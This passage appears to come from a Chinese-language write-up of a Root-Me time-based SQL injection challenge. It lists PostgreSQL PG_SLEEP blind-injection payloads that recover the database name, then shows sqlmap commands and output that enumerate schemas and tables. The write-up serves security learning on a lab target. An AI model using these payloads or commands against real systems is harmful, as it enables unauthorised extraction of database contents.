+<span class="token number">2</span><span class="token punctuation">;</span><span class="token punctuation">(</span><span class="token keyword">SELECT</span> <span class="token punctuation">(</span><span class="token keyword">CASE</span> <span class="token keyword">WHEN</span> <span class="token punctuation">(</span>ASCII<span class="token punctuation">(</span>SUBSTR<span class="token punctuation">(</span>CURRENT_DATABASE<span class="token punctuation">(</span><span class="token punctuation">)</span><span class="token punctuation">,</span><span class="token number">1</span><span class="token punctuation">,</span><span class="token number">1</span><span class="token punctuation">)</span><span class="token punctuation">)</span> <span class="token operator">></span> <span class="token number">64</span><span class="token punctuation">)</span> <span class="token keyword">THEN</span> PG_SLEEP<span class="token punctuation">(</span><span class="token number">5</span><span class="token punctuation">)</span> <span class="token keyword">ELSE</span> PG_SLEEP<span class="token punctuation">(</span><span class="token number">0</span><span class="token punctuation">)</span> <span class="token keyword">END</span><span class="token punctuation">)</span><span class="token punctuation">)</span><span class="token comment" spellcheck="true">--</span>
+
+<span class="token comment" spellcheck="true">// 猜测数据库名称的第 1 个字符 ASCII 码大于 98，页面发生延时，说明猜测正确，该字符范围为 (98, 127]</span>
+<span class="token number">2</span><span class="token punctuation">;</span><span class="token punctuation">(</span><span class="token keyword">SELECT</span> <span class="token punctuation">(</span><span class="token keyword">CASE</span> <span class="token keyword">WHEN</span> <span class="token punctuation">(</span>ASCII<span class="token punctuation">(</span>SUBSTR<span class="token punctuation">(</span>CURRENT_DATABASE<span class="token punctuation">(</span><span class="token punctuation">)</span><span class="token punctuation">,</span><span class="token number">1</span><span class="token punctuation">,</span><span class="token number">1</span><span class="token punctuation">)</span><span class="token punctuation">)</span> <span class="token operator">></span> <span class="token number">98</span><span class="token punctuation">)</span> <span class="token keyword">THEN</span> PG_SLEEP<span class="token punctuation">(</span><span class="token number">5</span><span class="token punctuation">)</span> <span class="token keyword">ELSE</span> PG_SLEEP<span class="token punctuation">(</span><span class="token number">0</span><span class="token punctuation">)</span> <span class="token keyword">END</span><span class="token punctuation">)</span><span class="token punctuation">)</span><span class="token comment" spellcheck="true">--</span>
+
+<span class="token comment" spellcheck="true">// 猜测数据库名称的第 1 个字符 ASCII 码大于 114，页面没有延时，说明猜测错误，该字符范围为 (98, 114]</span>
+<span class="token number">2</span><span class="token punctuation">;</span><span class="token punctuation">(</span><span class="token keyword">SELECT</span> <span class="token punctuation">(</span><span class="token keyword">CASE</span> <span class="token keyword">WHEN</span> <span class="token punctuation">(</span>ASCII<span class="token punctuation">(</span>SUBSTR<span class="token punctuation">(</span>CURRENT_DATABASE<span class="token punctuation">(</span><span class="token punctuation">)</span><span class="token punctuation">,</span><span class="token number">1</span><span class="token punctuation">,</span><span class="token number">1</span><span class="token punctuation">)</span><span class="token punctuation">)</span> <span class="token operator">></span> <span class="token number">114</span><span class="token punctuation">)</span> <span class="token keyword">THEN</span> PG_SLEEP<span class="token punctuation">(</span><span class="token number">5</span><span class="token punctuation">)</span> <span class="token keyword">ELSE</span> PG_SLEEP<span class="token punctuation">(</span><span class="token number">0</span><span class="token punctuation">)</span> <span class="token keyword">END</span><span class="token punctuation">)</span><span class="token punctuation">)</span><span class="token comment" spellcheck="true">--</span>
+
+<span class="token comment" spellcheck="true">// 猜测数据库名称的第 1 个字符 ASCII 码小于 106，页面发生延时，说明猜测正确，该字符范围为 (98, 106)</span>
+<span class="token number">2</span><span class="token punctuation">;</span><span class="token punctuation">(</span><span class="token keyword">SELECT</span> <span class="token punctuation">(</span><span class="token keyword">CASE</span> <span class="token keyword">WHEN</span> <span class="token punctuation">(</span>ASCII<span class="token punctuation">(</span>SUBSTR<span class="token punctuation">(</span>CURRENT_DATABASE<span class="token punctuation">(</span><span class="token punctuation">)</span><span class="token punctuation">,</span><span class="token number">1</span><span class="token punctuation">,</span><span class="token number">1</span><span class="token punctuation">)</span><span class="token punctuation">)</span> <span class="token operator">&lt;</span> <span class="token number">106</span><span class="token punctuation">)</span> <span class="token keyword">THEN</span> PG_SLEEP<span class="token punctuation">(</span><span class="token number">5</span><span class="token punctuation">)</span> <span class="token keyword">ELSE</span> PG_SLEEP<span class="token punctuation">(</span><span class="token number">0</span><span class="token punctuation">)</span> <span class="token keyword">END</span><span class="token punctuation">)</span><span class="token punctuation">)</span><span class="token comment" spellcheck="true">--</span>
+
+<span class="token comment" spellcheck="true">// 猜测数据库名称的第 1 个字符 ASCII 码小于 102，页面发生延时，说明猜测正确，该字符范围为 (98, 102)</span>
+<span class="token number">2</span><span class="token punctuation">;</span><span class="token punctuation">(</span><span class="token keyword">SELECT</span> <span class="token punctuation">(</span><span class="token keyword">CASE</span> <span class="token keyword">WHEN</span> <span class="token punctuation">(</span>ASCII<span class="token punctuation">(</span>SUBSTR<span class="token punctuation">(</span>CURRENT_DATABASE<span class="token punctuation">(</span><span class="token punctuation">)</span><span class="token punctuation">,</span><span class="token number">1</span><span class="token punctuation">,</span><span class="token number">1</span><span class="token punctuation">)</span><span class="token punctuation">)</span> <span class="token operator">&lt;</span> <span class="token number">102</span><span class="token punctuation">)</span> <span class="token keyword">THEN</span> PG_SLEEP<span class="token punctuation">(</span><span class="token number">5</span><span class="token punctuation">)</span> <span class="token keyword">ELSE</span> PG_SLEEP<span class="token punctuation">(</span><span class="token number">0</span><span class="token punctuation">)</span> <span class="token keyword">END</span><span class="token punctuation">)</span><span class="token punctuation">)</span><span class="token comment" spellcheck="true">--</span>
+
+<span class="token comment" spellcheck="true">// 猜测数据库名称的第 1 个字符 ASCII 码小于 100，页面发生延时，说明猜测正确，该字符范围为 (98, 100)</span>
+<span class="token number">2</span><span class="token punctuation">;</span><span class="token punctuation">(</span><span class="token keyword">SELECT</span> <span class="token punctuation">(</span><span class="token keyword">CASE</span> <span class="token keyword">WHEN</span> <span class="token punctuation">(</span>ASCII<span class="token punctuation">(</span>SUBSTR<span class="token punctuation">(</span>CURRENT_DATABASE<span class="token punctuation">(</span><span class="token punctuation">)</span><span class="token punctuation">,</span><span class="token number">1</span><span class="token punctuation">,</span><span class="token number">1</span><span class="token punctuation">)</span><span class="token punctuation">)</span> <span class="token operator">&lt;</span> <span class="token number">100</span><span class="token punctuation">)</span> <span class="token keyword">THEN</span> PG_SLEEP<span class="token punctuation">(</span><span class="token number">5</span><span class="token punctuation">)</span> <span class="token keyword">ELSE</span> PG_SLEEP<span class="token punctuation">(</span><span class="token number">0</span><span class="token punctuation">)</span> <span class="token keyword">END</span><span class="token punctuation">)</span><span class="token punctuation">)</span><span class="token comment" spellcheck="true">--</span>
+
+<span class="token comment" spellcheck="true">// 猜测数据库名称的第 1 个字符 ASCII 码等于 99，页面发生延时，说明猜测正确，该字符为 ASCII(99) = 'c'</span>
+<span class="token number">2</span><span class="token punctuation">;</span><span class="token punctuation">(</span><span class="token keyword">SELECT</span> <span class="token punctuation">(</span><span class="token keyword">CASE</span> <span class="token keyword">WHEN</span> <span class="token punctuation">(</span>ASCII<span class="token punctuation">(</span>SUBSTR<span class="token punctuation">(</span>CURRENT_DATABASE<span class="token punctuation">(</span><span class="token punctuation">)</span><span class="token punctuation">,</span><span class="token number">1</span><span class="token punctuation">,</span><span class="token number">1</span><span class="token punctuation">)</span><span class="token punctuation">)</span> <span class="token operator">=</span> <span class="token number">99</span><span class="token punctuation">)</span> <span class="token keyword">THEN</span> PG_SLEEP<span class="token punctuation">(</span><span class="token number">5</span><span class="token punctuation">)</span> <span class="token keyword">ELSE</span> PG_SLEEP<span class="token punctuation">(</span><span class="token number">0</span><span class="token punctuation">)</span> <span class="token keyword">END</span><span class="token punctuation">)</span><span class="token punctuation">)</span><span class="token comment" spellcheck="true">--</span><span aria-hidden="true" class="line-numbers-rows"><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span></span></code></pre>
+<p>再构造第 2 个字符的 payload 组如下，得到第 2 个字符为 <code>_</code>：</p>
+<pre class="line-numbers language-sql"><code class="language-sql"><span class="token comment" spellcheck="true">// 猜测数据库名称的第 2 个字符 ASCII 码大于 64，页面发生延时，说明猜测正确，该字符范围为 (64, 127]</span>
+<span class="token number">2</span><span class="token punctuation">;</span><span class="token punctuation">(</span><span class="token keyword">SELECT</span> <span class="token punctuation">(</span><span class="token keyword">CASE</span> <span class="token keyword">WHEN</span> <span class="token punctuation">(</span>ASCII<span class="token punctuation">(</span>SUBSTR<span class="token punctuation">(</span>CURRENT_DATABASE<span class="token punctuation">(</span><span class="token punctuation">)</span><span class="token punctuation">,</span><span class="token number">2</span><span class="token punctuation">,</span><span class="token number">1</span><span class="token punctuation">)</span><span class="token punctuation">)</span> <span class="token operator">></span> <span class="token number">64</span><span class="token punctuation">)</span> <span class="token keyword">THEN</span> PG_SLEEP<span class="token punctuation">(</span><span class="token number">5</span><span class="token punctuation">)</span> <span class="token keyword">ELSE</span> PG_SLEEP<span class="token punctuation">(</span><span class="token number">0</span><span class="token punctuation">)</span> <span class="token keyword">END</span><span class="token punctuation">)</span><span class="token punctuation">)</span><span class="token comment" spellcheck="true">--</span>
+
+<span class="token comment" spellcheck="true">// 猜测数据库名称的第 2 个字符 ASCII 码大于 98，页面没有延时，说明猜测错误，该字符范围为 (64, 98]</span>
+<span class="token number">2</span><span class="token punctuation">;</span><span class="token punctuation">(</span><span class="token keyword">SELECT</span> <span class="token punctuation">(</span><span class="token keyword">CASE</span> <span class="token keyword">WHEN</span> <span class="token punctuation">(</span>ASCII<span class="token punctuation">(</span>SUBSTR<span class="token punctuation">(</span>CURRENT_DATABASE<span class="token punctuation">(</span><span class="token punctuation">)</span><span class="token punctuation">,</span><span class="token number">2</span><span class="token punctuation">,</span><span class="token number">1</span><span class="token punctuation">)</span><span class="token punctuation">)</span> <span class="token operator">></span> <span class="token number">98</span><span class="token punctuation">)</span> <span class="token keyword">THEN</span> PG_SLEEP<span class="token punctuation">(</span><span class="token number">5</span><span class="token punctuation">)</span> <span class="token keyword">ELSE</span> PG_SLEEP<span class="token punctuation">(</span><span class="token number">0</span><span class="token punctuation">)</span> <span class="token keyword">END</span><span class="token punctuation">)</span><span class="token punctuation">)</span><span class="token comment" spellcheck="true">--</span>
+
+<span class="token comment" spellcheck="true">// 猜测数据库名称的第 2 个字符 ASCII 码小于 82，页面没有延时，说明猜测错误，该字符范围为 [82, 98]</span>
+<span class="token number">2</span><span class="token punctuation">;</span><span class="token punctuation">(</span><span class="token keyword">SELECT</span> <span class="token punctuation">(</span><span class="token keyword">CASE</span> <span class="token keyword">WHEN</span> <span class="token punctuation">(</span>ASCII<span class="token punctuation">(</span>SUBSTR<span class="token punctuation">(</span>CURRENT_DATABASE<span class="token punctuation">(</span><span class="token punctuation">)</span><span class="token punctuation">,</span><span class="token number">2</span><span class="token punctuation">,</span><span class="token number">1</span><span class="token punctuation">)</span><span class="token punctuation">)</span> <span class="token operator">&lt;</span> <span class="token number">82</span><span class="token punctuation">)</span> <span class="token keyword">THEN</span> PG_SLEEP<span class="token punctuation">(</span><span class="token number">5</span><span class="token punctuation">)</span> <span class="token keyword">ELSE</span> PG_SLEEP<span class="token punctuation">(</span><span class="token number">0</span><span class="token punctuation">)</span> <span class="token keyword">END</span><span class="token punctuation">)</span><span class="token punctuation">)</span><span class="token comment" spellcheck="true">--</span>
+
+<span class="token comment" spellcheck="true">// 猜测数据库名称的第 2 个字符 ASCII 码大于 90，页面发生延时，说明猜测正确，该字符范围为 (90, 98]</span>
+<span class="token number">2</span><span class="token punctuation">;</span><span class="token punctuation">(</span><span class="token keyword">SELECT</span> <span class="token punctuation">(</span><span class="token keyword">CASE</span> <span class="token keyword">WHEN</span> <span class="token punctuation">(</span>ASCII<span class="token punctuation">(</span>SUBSTR<span class="token punctuation">(</span>CURRENT_DATABASE<span class="token punctuation">(</span><span class="token punctuation">)</span><span class="token punctuation">,</span><span class="token number">2</span><span class="token punctuation">,</span><span class="token number">1</span><span class="token punctuation">)</span><span class="token punctuation">)</span> <span class="token operator">></span> <span class="token number">90</span><span class="token punctuation">)</span> <span class="token keyword">THEN</span> PG_SLEEP<span class="token punctuation">(</span><span class="token number">5</span><span class="token punctuation">)</span> <span class="token keyword">ELSE</span> PG_SLEEP<span class="token punctuation">(</span><span class="token number">0</span><span class="token punctuation">)</span> <span class="token keyword">END</span><span class="token punctuation">)</span><span class="token punctuation">)</span><span class="token comment" spellcheck="true">--</span>
+
+<span class="token comment" spellcheck="true">// 猜测数据库名称的第 2 个字符 ASCII 码大于 94，页面发生延时，说明猜测正确，该字符范围为 (94, 98]</span>
+<span class="token number">2</span><span class="token punctuation">;</span><span class="token punctuation">(</span><span class="token keyword">SELECT</span> <span class="token punctuation">(</span><span class="token keyword">CASE</span> <span class="token keyword">WHEN</span> <span class="token punctuation">(</span>ASCII<span class="token punctuation">(</span>SUBSTR<span class="token punctuation">(</span>CURRENT_DATABASE<span class="token punctuation">(</span><span class="token punctuation">)</span><span class="token punctuation">,</span><span class="token number">2</span><span class="token punctuation">,</span><span class="token number">1</span><span class="token punctuation">)</span><span class="token punctuation">)</span> <span class="token operator">></span> <span class="token number">94</span><span class="token punctuation">)</span> <span class="token keyword">THEN</span> PG_SLEEP<span class="token punctuation">(</span><span class="token number">5</span><span class="token punctuation">)</span> <span class="token keyword">ELSE</span> PG_SLEEP<span class="token punctuation">(</span><span class="token number">0</span><span class="token punctuation">)</span> <span class="token keyword">END</span><span class="token punctuation">)</span><span class="token punctuation">)</span><span class="token comment" spellcheck="true">--</span>
+
+<span class="token comment" spellcheck="true">// 猜测数据库名称的第 2 个字符 ASCII 码大于 96，页面没有延时，说明猜测错误，该字符范围为 (94, 96]</span>
+<span class="token number">2</span><span class="token punctuation">;</span><span class="token punctuation">(</span><span class="token keyword">SELECT</span> <span class="token punctuation">(</span><span class="token keyword">CASE</span> <span class="token keyword">WHEN</span> <span class="token punctuation">(</span>ASCII<span class="token punctuation">(</span>SUBSTR<span class="token punctuation">(</span>CURRENT_DATABASE<span class="token punctuation">(</span><span class="token punctuation">)</span><span class="token punctuation">,</span><span class="token number">2</span><span class="token punctuation">,</span><span class="token number">1</span><span class="token punctuation">)</span><span class="token punctuation">)</span> <span class="token operator">></span> <span class="token number">96</span><span class="token punctuation">)</span> <span class="token keyword">THEN</span> PG_SLEEP<span class="token punctuation">(</span><span class="token number">5</span><span class="token punctuation">)</span> <span class="token keyword">ELSE</span> PG_SLEEP<span class="token punctuation">(</span><span class="token number">0</span><span class="token punctuation">)</span> <span class="token keyword">END</span><span class="token punctuation">)</span><span class="token punctuation">)</span><span class="token comment" spellcheck="true">--</span>
+
+<span class="token comment" spellcheck="true">// 猜测数据库名称的第 2 个字符 ASCII 码等于 95，页面发生延时，说明猜测正确，该字符为 ASCII(95) = '_'</span>
+<span class="token number">2</span><span class="token punctuation">;</span><span class="token punctuation">(</span><span class="token keyword">SELECT</span> <span class="token punctuation">(</span><span class="token keyword">CASE</span> <span class="token keyword">WHEN</span> <span class="token punctuation">(</span>ASCII<span class="token punctuation">(</span>SUBSTR<span class="token punctuation">(</span>CURRENT_DATABASE<span class="token punctuation">(</span><span class="token punctuation">)</span><span class="token punctuation">,</span><span class="token number">2</span><span class="token punctuation">,</span><span class="token number">1</span><span class="token punctuation">)</span><span class="token punctuation">)</span> <span class="token operator">=</span> <span class="token number">95</span><span class="token punctuation">)</span> <span class="token keyword">THEN</span> PG_SLEEP<span class="token punctuation">(</span><span class="token number">5</span><span class="token punctuation">)</span> <span class="token keyword">ELSE</span> PG_SLEEP<span class="token punctuation">(</span><span class="token number">0</span><span class="token punctuation">)</span> <span class="token keyword">END</span><span class="token punctuation">)</span><span class="token punctuation">)</span><span class="token comment" spellcheck="true">--</span><span aria-hidden="true" class="line-numbers-rows"><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span></span></code></pre>
+<p>由于前面已经得知数据库名称长度为 15 ，若要通过二分法全部猜解出来，最坏的情况要发起 15 * 7 = 105 次猜测请求，非常繁琐且耗时，所以这里我就不再逐一罗列 payload 了。按照前面的步骤逐个字符猜下去，最终得到的数据库名称为 <code>c_webserveur_40</code> 。</p>
+<p>通过这个方法，完全可以实现拖库（即得到数据库中所有表名称、每个表的列、每一列的数据）。但是效率太低了，所以现在开始改用 sqlmap 完成这个过程。</p>
+<hr>
+<h2 id="可选：设置-sqlmap-代理"><a href="#可选：设置-sqlmap-代理" class="headerlink" title="可选：设置 sqlmap 代理"></a>可选：设置 sqlmap 代理</h2><p>由于前面已经通过 Burp Suite 构造了 HTTP 请求文件 <code>1552787207472.req</code>，就直接利用好了。</p>
+<p>执行 sqlmap 命令（不能直接复制用，<code>-r</code> 参数需根据实际使用的而定）：</p>
+<pre class="line-numbers language-shell"><code class="language-shell">sqlmap.py -r C:\Users\ADMINI~1\AppData\Local\Temp\\1552787207472.req<span aria-hidden="true" class="line-numbers-rows"><span></span></span></code></pre>
+<p>不过在天朝的同学很可能会出现如下连接失败的报错：</p>
+<pre class="line-numbers language-shell"><code class="language-shell">[09:46:50] [CRITICAL] unable to connect to the target URL. sqlmap is going to retry the request(s)<span aria-hidden="true" class="line-numbers-rows"><span></span></span></code></pre>
+<p><img src="https://cdn.jsdelivr.net/gh/lyy289065406/exp-blog@master/safe/ctf/rootme/web-server/sql-injection-time-based/imgs/05.png"></p>
+<p>目前 Rootme 还没有加 WAF ，所以这个错误不是 WAF 引起的，不需要考虑绕过。</p>
+<p>这是因为天朝网络的缘故，虽然 Rootme 还不在墙后，但是最好还是通过科学代理加速一下，例如 <a target="_blank" rel="noopener" href="https://github.com/shadowsocks">shadowsocks</a> 。</p>
+<p>sqlmap 可以通过 <code>--proxy</code> 添加科学代理，这次命令就正常执行了：</p>
+<pre class="line-numbers language-shell"><code class="language-shell">S:\04_work\BurpSuite>sqlmap.py -r C:\Users\ADMINI~1\AppData\Local\Temp\\1552787207472.req --proxy socks5://127.0.0.1:1080
+        ___
+       __H__
+ ___ ___[,]_____ ___ ___  {1.3.3.23#dev}
+|_ -| . [)]     | .'| . |
+|___|_  [.]_|_|_|__,|  _|
+      |_|V...       |_|   http://sqlmap.org
+
+[!] legal disclaimer: Usage of sqlmap for attacking targets without prior mutual consent is illegal. It is the end user's responsibility to obey all applicable local, state and federal laws. Developers assume no liability and are not responsible for any misuse or damage caused by this program
+
+[*] starting @ 09:47:41 /2019-03-17/
+
+[09:47:41] [INFO] parsing HTTP request from 'C:\Users\ADMINI~1\AppData\Local\Temp\\1552787207472.req'
+[09:47:41] [INFO] resuming back-end DBMS 'postgresql'
+[09:47:41] [INFO] testing connection to the target URL
+sqlmap resumed the following injection point(s) from stored session:
+---
+Parameter: member (GET)
+    Type: stacked queries
+    Title: PostgreSQL > 8.1 stacked queries (comment)
+    Payload: action=member&member=2;SELECT PG_SLEEP(5)--
+---
+[09:47:42] [INFO] the back-end DBMS is PostgreSQL
+web application technology: Nginx
+back-end DBMS: PostgreSQL
+[09:47:42] [INFO] fetched data logged to text files under 'C:\Users\Administrator\AppData\Local\sqlmap\output\challenge01.root-me.org'
+
+[*] ending @ 09:47:42 /2019-03-17/<span aria-hidden="true" class="line-numbers-rows"><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span></span></code></pre>
+<p><img src="https://cdn.jsdelivr.net/gh/lyy289065406/exp-blog@master/safe/ctf/rootme/web-server/sql-injection-time-based/imgs/06.png"></p>
+<hr>
+<h2 id="通过-sqlmap-获取数据库信息"><a href="#通过-sqlmap-获取数据库信息" class="headerlink" title="通过 sqlmap 获取数据库信息"></a>通过 sqlmap 获取数据库信息</h2><p>因为已经知道是延时注入，所以在使用 sqlmap 时需要添加延时时常参数 <code>--time-sec</code>。</p>
+<hr>
+<h3 id="获得所有数据库模式名称"><a href="#获得所有数据库模式名称" class="headerlink" title="获得所有数据库模式名称"></a>获得所有数据库模式名称</h3><p>首先通过 sqlmap 的 <code>--dbs</code> 参数查询所有库名：</p>
+<pre class="line-numbers language-shell"><code class="language-shell">S:\04_work\BurpSuite>sqlmap.py -r C:\Users\ADMINI~1\AppData\Local\Temp\\1552787207472.req --proxy socks5://127.0.0.1:1080 --time-sec=5 --dbs
+        ___
+       __H__
+ ___ ___["]_____ ___ ___  {1.3.3.23#dev}
+|_ -| . [)]     | .'| . |
+|___|_  [.]_|_|_|__,|  _|
+      |_|V...       |_|   http://sqlmap.org
+
+[!] legal disclaimer: Usage of sqlmap for attacking targets without prior mutual consent is illegal. It is the end user's responsibility to obey all applicable local, state and federal laws. Developers assume no liability and are not responsible for any misuse or damage caused by this program
+
+[*] starting @ 09:48:22 /2019-03-17/
+
+[09:48:22] [INFO] parsing HTTP request from 'C:\Users\ADMINI~1\AppData\Local\Temp\\1552787207472.req'
+[09:48:23] [INFO] resuming back-end DBMS 'postgresql'
+[09:48:23] [INFO] testing connection to the target URL
+sqlmap resumed the following injection point(s) from stored session:
+---
+Parameter: member (GET)
+    Type: stacked queries
+    Title: PostgreSQL > 8.1 stacked queries (comment)
+    Payload: action=member&member=2;SELECT PG_SLEEP(5)--
+---
+[09:48:24] [INFO] the back-end DBMS is PostgreSQL
+web application technology: Nginx
+back-end DBMS: PostgreSQL
+[09:48:24] [WARNING] schema names are going to be used on PostgreSQL for enumeration as the counterpart to database names on other DBMSes
+[09:48:24] [INFO] fetching database (schema) names
+[09:48:24] [INFO] fetching number of databases
+[09:48:24] [WARNING] time-based comparison requires larger statistical model, please wait.............................. (done)
+[09:48:47] [WARNING] it is very important to not stress the network connection during usage of time-based payloads to prevent potential disruptions
+3
+[09:48:59] [INFO] retrieved: information_schema
+[09:52:35] [INFO] retrieved: pg_catalog
+[09:54:43] [INFO] retrieved: public
+available databases [3]:
+[*] information_schema
+[*] pg_catalog
+[*] public
+
+[09:55:56] [INFO] fetched data logged to text files under 'C:\Users\Administrator\AppData\Local\sqlmap\output\challenge01.root-me.org'
+
+[*] ending @ 09:55:56 /2019-03-17/<span aria-hidden="true" class="line-numbers-rows"><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span></span></code></pre>
+<p>不难注意到，我们在前面查询到 <code>CURRENT_DATABASE()</code> 的值是 <code>c_webserveur_40</code> 。</p>
+<p>而这里通过 sqlmap 的 <code>--dbs</code> 获得的三个库名没有一个是 <code>c_webserveur_40</code> 。</p>
+<p>这是因为在 pgsql 中，数据库的分层结构是 database/schema/table 。</p>
+<p>而 <code>CURRENT_DATABASE()</code> 得到的是 database 名称，sqlmap 得到的是三个 schema 名称（schema 即数据库模式）。</p>
+<p><img src="https://cdn.jsdelivr.net/gh/lyy289065406/exp-blog@master/safe/ctf/rootme/web-server/sql-injection-time-based/imgs/07.png"></p>
+<hr>
+<h3 id="获得当前的数据库模式"><a href="#获得当前的数据库模式" class="headerlink" title="获得当前的数据库模式"></a>获得当前的数据库模式</h3><p>一般情况下，用户表都是存储在数据库模式 <code>public</code> 中的。</p>
+<p>要验证的话，可以通过 sqlmap 的 <code>--current-db</code> 参数获得当前的数据库模式：</p>
+<pre class="line-numbers language-shell"><code class="language-shell">S:\04_work\BurpSuite>sqlmap.py -r C:\Users\ADMINI~1\AppData\Local\Temp\\1552787207472.req --proxy socks5://127.0.0.1:1080 --time-sec=5 --current-db
+        ___
+       __H__
+ ___ ___[)]_____ ___ ___  {1.3.3.23#dev}
+|_ -| . [)]     | .'| . |
+|___|_  ["]_|_|_|__,|  _|
+      |_|V...       |_|   http://sqlmap.org
+
+[!] legal disclaimer: Usage of sqlmap for attacking targets without prior mutual consent is illegal. It is the end user's responsibility to obey all applicable local, state and federal laws. Developers assume no liability and are not responsible for any misuse or damage caused by this program
+
+[*] starting @ 09:57:13 /2019-03-17/
+
+[09:57:13] [INFO] parsing HTTP request from 'C:\Users\ADMINI~1\AppData\Local\Temp\\1552787207472.req'
+[09:57:13] [INFO] resuming back-end DBMS 'postgresql'
+[09:57:13] [INFO] testing connection to the target URL
+sqlmap resumed the following injection point(s) from stored session:
+---
+Parameter: member (GET)
+    Type: stacked queries
+    Title: PostgreSQL > 8.1 stacked queries (comment)
+    Payload: action=member&member=2;SELECT PG_SLEEP(5)--
+---
+[09:57:14] [INFO] the back-end DBMS is PostgreSQL
+web application technology: Nginx
+back-end DBMS: PostgreSQL
+[09:57:14] [INFO] fetching current database
+[09:57:14] [WARNING] time-based comparison requires larger statistical model, please wait.............................. (done)
+[09:57:39] [WARNING] it is very important to not stress the network connection during usage of time-based payloads to prevent potential disruptions
+public
+[09:58:49] [WARNING] on PostgreSQL you'll need to use schema names for enumeration as the counterpart to database names on other DBMSes
+current schema (equivalent to database on PostgreSQL): 'public'
+[09:58:49] [INFO] fetched data logged to text files under 'C:\Users\Administrator\AppData\Local\sqlmap\output\challenge01.root-me.org'
+
+[*] ending @ 09:58:49 /2019-03-17/<span aria-hidden="true" class="line-numbers-rows"><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span></span></code></pre>
+<p><img src="https://cdn.jsdelivr.net/gh/lyy289065406/exp-blog@master/safe/ctf/rootme/web-server/sql-injection-time-based/imgs/08.png"></p>
+<hr>
+<h3 id="获得当前数据库模式中的所有表名"><a href="#获得当前数据库模式中的所有表名" class="headerlink" title="获得当前数据库模式中的所有表名"></a>获得当前数据库模式中的所有表名</h3><p>知道当前数据库模式后，就可以通过 sqlmap 的 <code>-D</code> 参数指定模式名，再通过 <code>--tables</code> 参数查询这个模式下的所有表名：</p>
+<pre class="line-numbers language-shell"><code class="language-shell">S:\04_work\BurpSuite>sqlmap.py -r C:\Users\ADMINI~1\AppData\Local\Temp\\1552787207472.req --proxy socks5://127.0.0.1:1080 --time-sec=5 -D public --tables
+        ___
+       __H__
+ ___ ___[)]_____ ___ ___  {1.3.3.23#dev}
+|_ -| . [)]     | .'| . |
+|___|_  [.]_|_|_|__,|  _|
+      |_|V...       |_|   http://sqlmap.org
+
+[!] legal disclaimer: Usage of sqlmap for attacking targets without prior mutual consent is illegal. It is the end user's responsibility to obey all applicable local, state and federal laws. Developers assume no liability and are not responsible for any misuse or damage caused by this program
+
+[*] starting @ 10:02:26 /2019-03-17/
+
+[10:02:26] [INFO] parsing HTTP request from 'C:\Users\ADMINI~1\AppData\Local\Temp\\1552787207472.req'
+[10:02:26] [INFO] resuming back-end DBMS 'postgresql'
+[10:02:26] [INFO] testing connection to the target URL
+sqlmap resumed the following injection point(s) from stored session:
+---
+Parameter: member (GET)
+    Type: stacked queries
+    Title: PostgreSQL > 8.1 stacked queries (comment)
+    Payload: action=member&member=2;SELECT PG_SLEEP(5)--
+---
+[10:02:27] [INFO] the back-end DBMS is PostgreSQL
+web application technology: Nginx
+back-end DBMS: PostgreSQL
+[10:02:27] [INFO] fetching tables for database: 'public'
+[10:02:27] [INFO] fetching number of tables for database 'public'
+[10:02:27] [WARNING] time-based comparison requires larger statistical model, please wait.............................. (done)
+[10:02:50] [WARNING] it is very important to not stress the network connection during usage of time-based payloads to prevent potential disruptions
+1
+[10:02:57] [INFO] retrieved: users
+Database: public
+[1 table]
++-------+
+| users |
++-------+
+
+[10:03:59] [INFO] fetched data logged to text files under 'C:\Users\Administrator\AppData\Local\sqlmap\output\challenge01.root-me.org'
+
+[*] ending @ 10:03:59 /2019-03-17/<span aria-hidden="true" class="line-numbers-rows"><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span></span></code></pre>
+<p><img src="https://cdn.jsdelivr.net/gh/lyy289065406/exp-blog@master/safe/ctf/rootme/web-server/sql-injection-time-based/imgs/09.png"></p>
+<hr>
+<h3 id="获得指定表的表结构"><a href="#获得指定表的表结构" class="headerlink" title="获得指定表的表结构"></a>获得指定表的表结构</h3><p>很明显，<code>public</code> 模式下只有一张表 <code>users</code> 。</p>
+<p>可以通过 sqlmap 的 <code>-T</code> 参数指定这张表，再通过 <code>--columns</code> 参数查询其表结构：</p>
+<pre class="line-numbers language-shell"><code class="language-shell">S:\04_work\BurpSuite>sqlmap.py -r C:\Users\ADMINI~1\AppData\Local\Temp\\1552787207472.req --proxy socks5://127.0.0.1:1080 --time-sec=5 -D public -T users --columns
+        ___
+       __H__
+ ___ ___[(]_____ ___ ___  {1.3.3.23#dev}
+|_ -| . [(]     | .'| . |
+|___|_  [)]_|_|_|__,|  _|
+      |_|V...       |_|   http://sqlmap.org
+
+[!] legal disclaimer: Usage of sqlmap for attacking targets without prior mutual consent is illegal. It is the end user's responsibility to obey all applicable local, state and federal laws. Developers assume no liability and are not responsible for any misuse or damage caused by this program
+
+[*] starting @ 10:06:25 /2019-03-17/
+
+[10:06:25] [INFO] parsing HTTP request from 'C:\Users\ADMINI~1\AppData\Local\Temp\\1552787207472.req'
+[10:06:26] [INFO] resuming back-end DBMS 'postgresql'
+[10:06:26] [INFO] testing connection to the target URL
+sqlmap resumed the following injection point(s) from stored session:
+---
+Parameter: member (GET)
+    Type: stacked queries
